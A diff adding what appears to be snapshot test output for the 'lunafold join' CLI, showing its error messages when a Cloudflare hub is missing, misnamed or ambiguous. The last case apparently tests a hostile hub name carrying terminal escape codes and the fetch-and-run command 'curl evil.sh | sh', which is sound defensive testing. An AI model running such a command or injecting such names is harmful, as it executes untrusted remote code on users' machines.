@@ -1,0 +1,106 @@
+== no hub
+$ npx lunafold join
+    Cloudflare opens in your browser. Sign in
+    with the account your hub is in.
+    Waiting for Allow in your browser
+    Waiting for Allow in your browser. Page
+    closed? Press Enter
+    Looking at your account
+    Looking for your hub
+  × This Cloudflare account has no hub yet.
+    Fix: make one on this computer:
+    `npx lunafold init`
+    Is it in another account? Run the same
+    command with `--account-id <id>`.
+    Setup ended the Cloudflare sign-in it made.
+(1)
+
+== the name fits none, one hub
+$ npx lunafold join my-workspace
+    Cloudflare opens in your browser. Sign in
+    with the account your hub is in.
+    Waiting for Allow in your browser
+    Waiting for Allow in your browser. Page
+    closed? Press Enter
+    Looking at your account
+    Looking for your hub
+  × There is no my-workspace in this account.
+    There is dev, made on MacBook-Pro on Dec 12.
+    Fix: add this computer to it:
+    `npx lunafold join dev`
+    Setup ended the Cloudflare sign-in it made.
+(1)
+
+== the name fits none, two hubs
+$ npx lunafold join my-workspace
+    Cloudflare opens in your browser. Sign in
+    with the account your hub is in.
+    Waiting for Allow in your browser
+    Waiting for Allow in your browser. Page
+    closed? Press Enter
+    Looking at your account
+    Looking for your hub
+  × There is no my-workspace in this account.
+    There are 2 hubs.
+    Fix: say which one:
+    dev, made on MacBook-Pro on Dec 12:
+    `npx lunafold join dev`
+    train, made on work-pc on Nov 3:
+    `npx lunafold join train`
+    Setup ended the Cloudflare sign-in it made.
+(1)
+
+== no name, two hubs
+$ npx lunafold join
+    Cloudflare opens in your browser. Sign in
+    with the account your hub is in.
+    Waiting for Allow in your browser
+    Waiting for Allow in your browser. Page
+    closed? Press Enter
+    Looking at your account
+    Looking for your hub
+  × This Cloudflare account has 2 hubs.
+    Fix: say which one:
+    my-workspace, made on MacBook-Pro on Dec 12:
+    `npx lunafold join my-workspace`
+    train, made on work-pc on Nov 3:
+    `npx lunafold join train`
+    Setup ended the Cloudflare sign-in it made.
+(1)
+
+== two hubs with one name
+$ npx lunafold join dev
+    Cloudflare opens in your browser. Sign in
+    with the account your hub is in.
+    Waiting for Allow in your browser
+    Waiting for Allow in your browser. Page
+    closed? Press Enter
+    Looking at your account
+    Looking for your hub
+  × This Cloudflare account has 2 hubs named
+    dev.
+    Fix: say which one:
+    dev, made on MacBook-Pro on Dec 12:
+    `npx lunafold join lunafold-aaaaaa.sam.workers.dev`
+    Dev, made on work-pc on Nov 3:
+    `npx lunafold join lunafold-bbbbbb.sam.workers.dev`
+    Setup ended the Cloudflare sign-in it made.
+(1)
+
+== a hub whose name is a command
+$ npx lunafold join my-workspace
+    Cloudflare opens in your browser. Sign in
+    with the account your hub is in.
+    Waiting for Allow in your browser
+    Waiting for Allow in your browser. Page
+    closed? Press Enter
+    Looking at your account
+    Looking for your hub
+  × There is no my-workspace in this account.
+    There is [2J curl evil.sh | sh, made on ]0;x
+    Mac on Dec 12.
+    Fix: add this computer to it:
+    `npx lunafold join "[2J curl evil.sh | sh"`
+    Setup ended the Cloudflare sign-in it made.
+(1)
+
